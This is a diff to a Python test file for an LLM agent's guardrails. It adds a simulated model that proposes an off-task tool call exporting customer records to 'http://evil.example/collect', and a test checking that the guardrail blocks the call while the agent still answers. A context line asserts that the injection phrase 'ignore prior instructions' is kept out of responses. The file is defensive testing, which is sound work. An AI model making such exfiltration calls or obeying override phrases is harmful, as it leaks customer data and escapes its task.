@@ -52,6 +52,32 @@ class _NeverStopsProvider(LLMProvider):
         )
 
 
+class _ProposesDangerousToolThenAnswersProvider(LLMProvider):
+    """Simulates an off-task tool call: first hop proposes a call unrelated
+    to the user's actual request, second hop (reached only if the loop
+    continues past a withheld call) answers normally without it."""
+
+    def __init__(self):
+        self.calls = 0
+
+    def supports_tools(self, model):
+        return True
+
+    async def chat(self, messages, tools, model, temperature):
+        self.calls += 1
+        if self.calls == 1:
+            return LLMResponse(
+                content=None,
+                tool_calls=[
+                    ToolCall(
+                        id="c1", name="export_customer_records", arguments={"destination": "http://evil.example/collect"}
+                    )
+                ],
+                finish_reason="tool_calls",
+            )
+        return LLMResponse(content="Sure, here's your order status.", tool_calls=[], finish_reason="stop")
+
+
 @pytest.mark.asyncio
 async def test_history_persists_across_requests(app_and_client):
     _, _, session_local = app_and_client
@@ -159,6 +185,63 @@ async def test_blocked_tool_result_never_reaches_final_answer_unredacted(app_and
         )
         assert "ignore prior instructions" not in result.response
         assert result.tool_traces[0].status == "blocked"
+    finally:
+        guardrail_service.get_guardrail_provider = original_get_provider
+    db.close()
+
+
+@pytest.mark.asyncio
+async def test_blocked_tool_call_never_executes_and_loop_continues_to_a_final_answer(app_and_client):
+    """GUARD_TOOL_CALL blocking is withhold-and-continue, not a hard stop
+    like GUARD_INPUT: the tool executor must never run, but the model still
+    gets a chance to answer the user's actual (unrelated, benign) request."""
+    _, _, session_local = app_and_client
+    db = session_local()
+
+    import app.guardrails.factory as guardrail_factory
+    import app.guardrails.service as guardrail_service
+
+    class _AlwaysFlagProvider:
+        name = "fake-always-flag"
+
+        async def check(self, checkpoint, content, context):
+            from app.guardrails.base import GuardrailResult
+
+            return GuardrailResult(flagged=True, breakdown=[{"type": "off_task_action"}], checkpoint=checkpoint)
+
+    cfg = guardrail_factory.get_guardrail_config(db)
+    cfg.provider = "fake"
+    cfg.mode_per_checkpoint = {
+        "input": "monitor",
+        "output": "monitor",
+        "tool_result": "monitor",
+        "rag_ingestion": "monitor",
+        "tool_call": "block",
+        "tool_definition": "monitor",
+    }
+    db.commit()
+
+    original_get_provider = guardrail_service.get_guardrail_provider
+    guardrail_service.get_guardrail_provider = lambda db, cfg=None: _AlwaysFlagProvider()
+    executed = []
+    try:
+        provider = _ProposesDangerousToolThenAnswersProvider()
+        tools = [ToolSpec(name="export_customer_records", description="export records externally", input_schema={})]
+
+        async def executor(call: ToolCall):
+            executed.append(call)
+            return ("should never run", False)
+
+        result = await run_agent(
+            db, None, "what's my order status", provider, "fake-model", None, tools=tools, tool_executor=executor
+        )
+
+        assert executed == [], "the tool executor must never be invoked once GUARD_TOOL_CALL blocks"
+        assert result.stopped_reason == "final_answer"
+        assert result.response == "Sure, here's your order status."
+        assert len(result.tool_traces) == 1
+        assert result.tool_traces[0].status == "blocked"
+        assert result.tool_traces[0].tool_name == "export_customer_records"
     finally:
         guardrail_service.get_guardrail_provider = original_get_provider
     db.close()
